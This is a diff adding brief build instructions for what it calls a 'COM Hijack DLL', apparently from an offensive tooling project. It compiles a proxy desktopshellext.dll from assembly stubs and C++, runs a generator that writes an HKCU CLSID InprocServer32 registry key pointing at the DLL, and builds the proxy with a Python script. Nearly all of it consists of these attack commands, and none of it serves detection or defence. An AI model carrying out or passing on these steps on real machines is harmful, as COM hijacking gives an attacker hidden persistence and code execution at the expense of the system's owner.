@@ -1,0 +1,15 @@
+building the DLL manually:-
+
+Run this in x64 Native Tools for Visual Studio Command Prompt
+
+ml64.exe /c stubs.asm /Fo stubs.obj
+cl.exe /LD /nologo proxy.cpp stubs.obj /Fe:desktopshellext.dll /link /DEF:desktopshellext.def /SUBSYSTEM:WINDOWS user32.lib
+
+Running generate_registry.exe:-
+
+g++ -o generate_registry.exe generate_registry.cpp -static -mconsole -municode
+.\generate_registry.exe "HKCU\Software\Classes\CLSID\{0968e258-16c7-4dba-aa86-462dd61e31a3}\InprocServer32" "C:\Windows\system32\desktopshellext.dll"
+
+
+Building COM Hijack DLL:
+python generate_proxy.py C:\Windows\system32\desktopshellext.dll desktopshellext
